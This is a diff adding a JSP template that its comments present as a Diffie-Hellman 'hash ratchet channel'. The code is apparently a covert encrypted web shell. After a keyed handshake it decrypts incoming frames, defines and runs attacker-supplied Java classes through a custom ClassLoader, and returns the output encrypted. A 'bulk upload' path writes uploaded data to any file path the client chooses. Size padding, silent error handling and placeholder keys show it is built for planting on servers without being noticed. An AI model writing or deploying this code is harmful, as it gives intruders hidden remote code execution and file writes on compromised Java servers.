@@ -1,0 +1,291 @@
+<%@ page contentType="text/plain; charset=utf-8" language="java" %>
+<%@ page import="java.math.BigInteger,java.security.*,javax.crypto.*,javax.crypto.spec.*,java.io.*,java.util.*,java.util.concurrent.ConcurrentHashMap,java.util.concurrent.ConcurrentMap,javax.servlet.http.HttpServletRequest,javax.servlet.http.HttpServletResponse,javax.servlet.jsp.JspWriter" %>
+<%!
+// One-time-DH + hash ratchet channel. Only DH public values go on the wire.
+// The chain lives in a static ConcurrentMap (per deployed JSP class); no files.
+// Java 6 基线：Base64 / AES-256-CTR 自实现，不依赖 java.util.Base64 与 GCM/CTR provider。
+{{JVM_CRYPTO1}}
+static byte[] UA(String s)throws Exception{return s.getBytes("UTF-8");}
+static String S8(byte[] b)throws Exception{return new String(b,"UTF-8");}
+static final byte[] KEY = UB("{{MAGIC_KEY_B64}}");
+static final BigInteger P = new BigInteger(1, UB("{{MAGIC_PRIME_DEC}}"));
+static final int MAXU = 16;
+static final long TTL = 120;
+
+static final class ST {
+  byte[] k, p; int u; long t; boolean pu;
+  ST(byte[] k, byte[] p, int u, long t, boolean pu) { this.k=k; this.p=p; this.u=u; this.t=t; this.pu=pu; }
+}
+static final ConcurrentMap<String,ST> MAP = new ConcurrentHashMap<String,ST>();
+static final Object LOCK = new Object();
+
+static byte[] RB(int n){byte[] b=new byte[n];new SecureRandom().nextBytes(b);return b;}
+static byte[] CB(byte[]... a){int t=0;for(byte[] x:a)t+=x.length;byte[] r=new byte[t];int o=0;for(byte[] x:a){System.arraycopy(x,0,r,o,x.length);o+=x.length;}return r;}
+static byte[] SA(byte[] d)throws Exception{return MessageDigest.getInstance("SHA-256").digest(d);}
+static byte[] HM(byte[] k,byte[] d)throws Exception{Mac m=Mac.getInstance("HmacSHA256");m.init(new SecretKeySpec(k,"HmacSHA256"));return m.doFinal(d);}
+static byte[] TAG(byte[] k,String label,byte[] a,byte[] b)throws Exception{return Arrays.copyOf(HM(k,CB(AS(label),a,b)),4);}
+static boolean EQ(byte[] a,byte[] b){return MessageDigest.isEqual(a,b);}
+static byte[] AS(String s)throws Exception{return s.getBytes("US-ASCII");}
+static byte[] AC(byte[] k,byte[] iv,byte[] data)throws Exception{
+Cipher c=Cipher.getInstance("AES/ECB/NoPadding");
+c.init(Cipher.ENCRYPT_MODE,new SecretKeySpec(k,"AES"));
+byte[] cb=iv.clone();byte[] o=new byte[data.length];
+for(int i=0;i<data.length;i+=16){byte[] ks=c.doFinal(cb);int m=Math.min(16,data.length-i);for(int j=0;j<m;j++)o[i+j]=(byte)(data[i+j]^ks[j]);for(int j=15;j>=0;j--){cb[j]++;if(cb[j]!=0)break;}}
+return o;
+}
+static byte[] E(byte[] k)throws Exception{return SA(CB(k,AS("aspa-e")));}
+static byte[] M(byte[] k)throws Exception{return SA(CB(k,AS("aspa-m")));}
+static byte[] STEP(byte[] k)throws Exception{return HM(k,AS("aspa-step"));}
+static byte[] ROOT(byte[] z,byte[] key,byte[] c,byte[] s,byte[] r,byte[] r2)throws Exception{return SA(CB(z,key,c,s,r,r2,AS("aspa-root")));}
+static byte[] MIX(byte[] kp,byte[] root)throws Exception{return HM(CB(HM(kp,AS("aspa-mix")),HM(root,AS("aspa-mix"))),AS("aspa-step2"));}
+
+static byte[] FB(BigInteger v,int n){
+  byte[] raw=v.toByteArray(); int off=0;
+  if(raw.length>1&&raw[0]==0)off=1;
+  int len=raw.length-off;
+  if(len>n){off+=len-n;len=n;}
+  byte[] out=new byte[n];
+  System.arraycopy(raw,off,out,n-len,len);
+  return out;
+}
+// v3: LEN=4B (R16|LEN4|CT|TAG4).
+static boolean PK(int n){
+  if(n<24)return false;
+  int[] B={64,128,256,512,1024,2048,4096};
+  for(int b:B)if(n==b)return true;
+  return n>4096&&n%4096==0;
+}
+static int PL(int total){
+  int[] B={64,128,256,512,1024,2048,4096};
+  for(int b:B)if(total<=b)return b;
+  return ((total+4095)/4096)*4096;
+}
+static byte[] BUILD(byte[] k,String label,byte[] data)throws Exception{
+  if(data.length>Integer.MAX_VALUE-64)return null;
+  byte[] r=RB(16);
+  int base=16+4+data.length+4, total=PL(base), pad=total-base;
+  byte[] block=new byte[total-20];
+  block[0]=(byte)(data.length>>24); block[1]=(byte)(data.length>>16); block[2]=(byte)(data.length>>8); block[3]=(byte)data.length;
+  System.arraycopy(data,0,block,4,data.length);
+  if(pad>0){byte[] p=RB(pad);System.arraycopy(p,0,block,4+data.length,pad);}
+  byte[] ct=AC(E(k),r,block);
+  return CB(r,ct,TAG(M(k),label,r,ct));
+}
+static byte[] OPEN(byte[] f,byte[] k,String label)throws Exception{
+  if(f.length<24)return null;
+  byte[] r=Arrays.copyOfRange(f,0,16);
+  byte[] ct=Arrays.copyOfRange(f,16,f.length-4);
+  byte[] tag=Arrays.copyOfRange(f,f.length-4,f.length);
+  if(!EQ(tag,TAG(M(k),label,r,ct)))return null;
+  byte[] block=AC(E(k),r,ct);
+  int n=((block[0]&0xff)<<24)|((block[1]&0xff)<<16)|((block[2]&0xff)<<8)|(block[3]&0xff);
+  if(n<0||n>block.length-4)return null;
+  return Arrays.copyOfRange(block,4,4+n);
+}
+static boolean TK(byte[] f,byte[] k,String label)throws Exception{
+  if(!PK(f.length))return false;
+  byte[] r=Arrays.copyOfRange(f,0,16);
+  byte[] ct=Arrays.copyOfRange(f,16,f.length-4);
+  byte[] tag=Arrays.copyOfRange(f,f.length-4,f.length);
+  return EQ(tag,TAG(M(k),label,r,ct));
+}
+static void WIPE(ST s){if(s==null)return;if(s.k!=null)Arrays.fill(s.k,(byte)0);if(s.p!=null)Arrays.fill(s.p,(byte)0);}
+
+static class L2 extends ClassLoader{L2(ClassLoader c){super(c);}Class<?> apply(byte[] b){return defineClass(b,0,b.length);}}
+static Object run(byte[] p)throws Exception{
+int l=((p[0]&255)<<24)|((p[1]&255)<<16)|((p[2]&255)<<8)|(p[3]&255);
+byte[] k=java.util.Arrays.copyOfRange(p,4,4+l);
+int o=4+l,n=((p[o]&255)<<8)|(p[o+1]&255);o+=2;
+String[] a=new String[n];
+for(int i=0;i<n;i++){int z=((p[o]&255)<<24)|((p[o+1]&255)<<16)|((p[o+2]&255)<<8)|(p[o+3]&255);o+=4;a[i]=new String(p,o,z,"UTF-8");o+=z;}
+return ((java.util.concurrent.Callable<?>)new L2(Thread.currentThread().getContextClassLoader()).apply(k).getConstructors()[0].newInstance((Object)a)).call();
+}
+
+// Native bulk upload: register('U2')/close('U3') plaintext frames are intercepted
+// before ASEX dispatch; chunks arrive as raw AES-CBC+HMAC POSTs (?u=token&o=offset).
+static final ConcurrentMap<String,BK> BULK=new ConcurrentHashMap<String,BK>();
+static final class BK{byte[] ek,mk;String path;BK(byte[] e,byte[] m,String s){ek=e;mk=m;path=s;}}
+static Object execPlain(byte[] p)throws Exception{
+  if(p.length>=34&&(p[0]==(byte)'U')&&(p[1]==(byte)'2'||p[1]==(byte)'3'))return bulk(p);
+  return run(p);
+}
+static String bulk(byte[] p)throws Exception{
+  String tok=new String(p,2,32,"US-ASCII");
+  if(!tok.matches("[0-9a-f]{32}"))return "ERR:TOKEN";
+  if(p[1]==(byte)'3'){
+    BK st=BULK.remove(tok);
+    if(st==null)return "ERR:NOTOKEN";
+    java.io.File f=new java.io.File(st.path);
+    return "OK\t"+(f.exists()?f.length():0);
+  }
+  if(p.length<99)return "ERR:SHORT";
+  byte[] ek=Arrays.copyOfRange(p,34,66),mk=Arrays.copyOfRange(p,66,98);
+  int nul=-1;for(int i=98;i<p.length;i++)if(p[i]==0){nul=i;break;}
+  if(nul<=98)return "ERR:PATH";
+  String path=new String(p,98,nul-98,"UTF-8");
+  java.io.FileOutputStream fos=new java.io.FileOutputStream(path,false);fos.close();
+  BULK.put(tok,new BK(ek,mk,path));
+  return "OK";
+}
+static void bulkPost(HttpServletRequest req,HttpServletResponse resp,JspWriter out)throws Exception{
+  String tok=req.getParameter("u");
+  resp.setContentType("text/plain; charset=utf-8");
+  BK st=tok==null?null:BULK.get(tok);
+  if(st==null){resp.setStatus(404);return;}
+  ByteArrayOutputStream bb=new ByteArrayOutputStream();
+  InputStream is2=req.getInputStream();byte[] b2=new byte[8192];int rd2;
+  while((rd2=is2.read(b2))>0)bb.write(b2,0,rd2);
+  byte[] body=bb.toByteArray();
+  if(body.length<52){out.write("ERR:BODY");return;}
+  byte[] macGot=Arrays.copyOfRange(body,body.length-32,body.length);
+  Mac mac=Mac.getInstance("HmacSHA256");mac.init(new SecretKeySpec(st.mk,"HmacSHA256"));
+  byte[] macExp=mac.doFinal(Arrays.copyOfRange(body,0,body.length-32));
+  if(!EQ(macGot,macExp)){out.write("ERR:MAC");return;}
+  byte[] iv=Arrays.copyOfRange(body,0,16);
+  int plen=((body[16]&255)<<24)|((body[17]&255)<<16)|((body[18]&255)<<8)|(body[19]&255);
+  byte[] ct=Arrays.copyOfRange(body,20,body.length-32);
+  Cipher c=Cipher.getInstance("AES/CBC/PKCS5Padding");
+  c.init(Cipher.DECRYPT_MODE,new SecretKeySpec(st.ek,"AES"),new IvParameterSpec(iv));
+  byte[] plain=c.doFinal(ct);
+  if(plain.length!=plen){out.write("ERR:DEC");return;}
+  java.io.File f=new java.io.File(st.path);
+  long cur=f.exists()?f.length():0;
+  String os=req.getParameter("o");
+  if(os!=null){long want=Long.parseLong(os);if(want!=cur){out.write("ERR_OFF:"+cur);return;}}
+  java.io.RandomAccessFile raf=new java.io.RandomAccessFile(f,"rw");
+  raf.seek(cur);raf.write(plain);raf.close();
+  out.write("OK\t"+(cur+plain.length));
+}
+
+%>
+<%
+  try{
+    if(request.getParameter("u")!=null){bulkPost(request,response,out);return;}
+    ByteArrayOutputStream baos=new ByteArrayOutputStream();
+    InputStream is=request.getInputStream();
+    byte[] buf=new byte[4096];int rd;
+    while((rd=is.read(buf))>0)baos.write(buf,0,rd);
+    String rawBody=S8(baos.toByteArray()).trim();
+    byte[] frame;
+    try{frame=UB(rawBody);}catch(Throwable t){response.setStatus(400);return;}
+    if(frame==null||frame.length<24){response.setStatus(400);return;}
+
+    synchronized(LOCK){
+      long now=System.currentTimeMillis()/1000;
+
+      // Handshake: R(16) || C(256) || T(4)
+      if(frame.length==276){
+        byte[] r=Arrays.copyOfRange(frame,0,16);
+        byte[] c=Arrays.copyOfRange(frame,16,272);
+        byte[] tag=Arrays.copyOfRange(frame,272,276);
+        if(EQ(tag,TAG(KEY,"aspa-hs0",r,c))){
+          BigInteger cd=new BigInteger(1,c);
+          if(cd.compareTo(BigInteger.ONE)<=0||cd.compareTo(P.subtract(BigInteger.ONE))>=0){response.setStatus(400);return;}
+          BigInteger y=new BigInteger(1,RB(32));
+          if(y.compareTo(BigInteger.valueOf(2))<0)y=BigInteger.valueOf(2);
+          byte[] s=FB(BigInteger.valueOf(2).modPow(y,P),256);
+          byte[] z=FB(cd.modPow(y,P),256);
+          byte[] r2=RB(16);
+          ST cur=MAP.get("s");
+          byte[] base=KEY;
+          if(cur!=null)base=(cur.pu&&cur.p!=null)?cur.p:cur.k;
+          byte[] knew=MIX(base,ROOT(z,KEY,c,s,r,r2));
+          if(cur!=null)WIPE(cur);
+          MAP.put("s",new ST(knew,knew.clone(),0,now,false));
+          response.setContentType("text/plain; charset=utf-8");
+          out.write(B64(CB(r2,s,TAG(KEY,"aspa-hs1",r2,s))));
+          out.flush();
+          return;
+        }
+      }
+
+      // Piggyback re-root: handshake(276) || command(padded) in one request.
+      // The command runs under the OLD chain key (or window-1 prev); the new
+      // root (based on the key that decrypted the command) replaces the state
+      // for the next command. Response: handshakeResp(276) || commandResp.
+      if(frame.length>276&&!PK(frame.length)&&PK(frame.length-276)){
+        byte[] h=Arrays.copyOfRange(frame,0,276);
+        byte[] cf=Arrays.copyOfRange(frame,276,frame.length);
+        byte[] r=Arrays.copyOfRange(h,0,16);
+        byte[] c=Arrays.copyOfRange(h,16,272);
+        byte[] tag=Arrays.copyOfRange(h,272,276);
+        if(!EQ(tag,TAG(KEY,"aspa-hs0",r,c))){response.setStatus(400);return;}
+        BigInteger cd=new BigInteger(1,c);
+        if(cd.compareTo(BigInteger.ONE)<=0||cd.compareTo(P.subtract(BigInteger.ONE))>=0){response.setStatus(400);return;}
+        ST st0=MAP.get("s");
+        if(st0==null){response.setStatus(440);return;}
+        byte[] useK=null;
+        if(TK(cf,st0.k,"aspa-cmd")){useK=st0.k;}
+        else if(st0.p!=null&&TK(cf,st0.p,"aspa-cmd")){
+          if(st0.pu){response.setStatus(440);return;}
+          useK=st0.p;
+        }
+        if(useK==null){response.setStatus(400);return;}
+        byte[] plain=OPEN(cf,useK,"aspa-cmd");
+        if(plain==null){response.setStatus(400);return;}
+        String output;
+        try{Object result=execPlain(plain);output=(result==null)?"":String.valueOf(result);}catch(Throwable ex){output="ERROR:"+String.valueOf(ex);}
+        byte[] resp=BUILD(useK,"aspa-rsp",UA(output));
+        if(resp==null){response.setStatus(500);return;}
+        BigInteger y=new BigInteger(1,RB(32));
+        if(y.compareTo(BigInteger.valueOf(2))<0)y=BigInteger.valueOf(2);
+        byte[] s=FB(BigInteger.valueOf(2).modPow(y,P),256);
+        byte[] z=FB(cd.modPow(y,P),256);
+        byte[] r2=RB(16);
+        byte[] knew=MIX(useK,ROOT(z,KEY,c,s,r,r2));
+        WIPE(st0);
+        MAP.put("s",new ST(knew,knew.clone(),0,now,false));
+        response.setContentType("text/plain; charset=utf-8");
+        out.write(B64(CB(CB(r2,s,TAG(KEY,"aspa-hs1",r2,s)),resp)));
+        out.flush();
+        return;
+      }
+
+      if(!PK(frame.length)){response.setStatus(400);return;}
+      ST st=MAP.get("s");
+      if(st==null){response.setStatus(440);return;}
+
+      if(TK(frame,st.k,"aspa-cmd")){
+        if(st.u+1>=MAXU||now-st.t>TTL){response.setStatus(440);return;}
+        byte[] plain=OPEN(frame,st.k,"aspa-cmd");
+        if(plain==null){response.setStatus(400);return;}
+        String output;
+        try{
+          Object result=execPlain(plain);
+          output=(result==null)?"":String.valueOf(result);
+        }catch(Throwable ex){output="ERROR:"+String.valueOf(ex);}
+        byte[] resp=BUILD(st.k,"aspa-rsp",UA(output));
+        if(resp==null){response.setStatus(500);return;}
+        byte[] next=STEP(st.k);
+        ST ns=new ST(next,st.k,st.u+1,now,false);
+        if(st.p!=null)Arrays.fill(st.p,(byte)0);
+        MAP.put("s",ns);
+        response.setContentType("text/plain; charset=utf-8");
+        out.write(B64(resp));
+        out.flush();
+        return;
+      }
+
+      if(st.p!=null&&TK(frame,st.p,"aspa-cmd")){
+        if(st.pu){response.setStatus(440);return;}
+        byte[] plain=OPEN(frame,st.p,"aspa-cmd");
+        if(plain==null){response.setStatus(400);return;}
+        String output;
+        try{
+          Object result=execPlain(plain);
+          output=(result==null)?"":String.valueOf(result);
+        }catch(Throwable ex){output="ERROR:"+String.valueOf(ex);}
+        byte[] resp=BUILD(st.p,"aspa-rsp",UA(output));
+        if(resp==null){response.setStatus(500);return;}
+        MAP.put("s",new ST(st.k,st.p,st.u,now,true));
+        response.setContentType("text/plain; charset=utf-8");
+        out.write(B64(resp));
+        out.flush();
+        return;
+      }
+    }
+    response.setStatus(400);
+  }catch(Throwable _e){
+    if(!response.isCommitted())response.setStatus(500);
+  }
+%>
